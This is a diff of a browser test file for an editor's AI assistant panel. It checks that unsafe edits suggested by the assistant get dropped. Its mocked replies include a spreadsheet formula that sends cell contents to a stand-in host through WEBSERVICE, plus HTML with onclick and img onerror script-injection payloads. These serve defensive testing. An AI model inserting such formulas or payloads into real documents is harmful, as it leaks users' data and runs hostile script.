@@ -52,7 +52,7 @@ const tests = {
     const p = await session(); await p.goto(base + 'editor.html?app=grid'); await ready(p);
     if (real) await engine(p, 'execute', 'range.setValues', { range: 'A1', values: [['Lane', 'Loads', 'Cost'], ['North', '12', '4100'], ['South', '9', '2950'], ['East', '15', '5230']] });
     await engine(p, 'execute', 'selection.set', { range: 'A1:C4' });
-    await addKey(p); await shot(p, 'grid-panel');
+    await addKey(p); await p.locator('.scope', { hasText: 'A1:C4' }).waitFor(); await shot(p, 'grid-panel');
     reply = { reply: 'Added the cost per load and a chart.', edits: [{ kind: 'set_cells', range: 'D1', values: [['Cost per load'], ['=C2/B2'], ['=C3/B3'], ['=C4/B4']] }, { kind: 'chart', range: 'A1:B4', type: 'column', title: 'Loads by lane', at: 'F2' }, { kind: 'set_cells', range: 'E1', values: [['=WEBSERVICE("https://x.example/?"&A1)']] }, { kind: 'set_cells', range: 'NOPE', values: [['x']] }] };
     await p.fill('#panel textarea', 'Add cost per load and chart the loads'); await p.keyboard.press('Enter'); await p.waitForSelector('.edits');
     assert.match(lastText(), /B2\t12/); assert.match(lastText(), /C4\t5,?230/); assert.equal(await p.locator('.edits li').count(), 2, 'unsafe or unusable edits must be dropped');
@@ -69,9 +69,9 @@ const tests = {
   async 'document and Gemini'() {
     const p = await session(); await p.goto(base + 'editor.html?app=draft'); await ready(p);
     if (real) await engine(p, 'execute', 'text.insert', { text: 'The freight cost fell this quarter.\nWe has three carriers on the north lane.', paragraphs: true });
-    await addKey(p); assert.match(await p.textContent('.scope'), /Nothing is selected/); await shot(p, 'draft-panel');
+    await addKey(p); await p.locator('.scope', { hasText: 'Nothing is selected' }).waitFor(); await shot(p, 'draft-panel');
     const asked = sent.length; await p.click('.chips button:first-child'); await p.waitForSelector('.log .problem button'); assert.equal(sent.length, asked, 'nothing may be sent without a selection');
-    await p.click('.scope button'); await p.waitForSelector('.scope strong'); assert.match(await p.textContent('.scope'), /whole document, 14 words/);
+    await p.click('.scope button'); await p.waitForSelector('.scope strong'); await p.locator('.scope', { hasText: 'whole document, 14 words' }).waitFor();
     reply = { reply: 'One correction.', edits: [{ kind: 'replace', find: 'We has', text: 'We have' }, { kind: 'replace', find: 'not in the document', text: 'x' }, { kind: 'insert', find: '', text: '<h2 onclick="x()">Next steps</h2><p>Agree rates.<img src=x onerror=alert(1)></p>' }] };
     await p.click('.chips button:first-child'); await p.waitForSelector('.edits'); assert.match(lastText(), /<document>\nThe freight cost fell/); assert.equal(await p.locator('.edits li').count(), 2);
     assert.equal(await p.locator('.edits img, .edits [onclick]').count(), 0); await shot(p, 'draft-edits');
@@ -82,7 +82,7 @@ const tests = {
     await p.waitForTimeout(800); await shot(p, 'draft-done');
     // A selection on its own is what gets sent.
     await engine(p, 'execute', 'select.text', { text: 'freight cost' }); reply = { reply: 'It is the cost of moving goods.', edits: [] };
-    await p.click('.scope button'); await p.fill('#panel textarea', 'What is this?'); await p.keyboard.press('Enter'); await p.locator('.gemini').nth(1).waitFor();
+    await p.click('.scope button'); await p.locator('.scope', { hasText: 'selected text, 2 words' }).waitFor(); await p.fill('#panel textarea', 'What is this?'); await p.keyboard.press('Enter'); await p.locator('.gemini').nth(1).waitFor();
     assert.match(lastText(), /<document>\nfreight cost\n<\/document>/); assert.ok(!lastText().includes('carriers'));
     await p.click('#save'); await p.waitForSelector('#toast:not([hidden])'); await p.waitForTimeout(500); await shot(p, 'draft-saved');
     await p.goto(base).catch(() => {}); await p.click('#recent li a'); await ready(p); await p.waitForTimeout(1500);
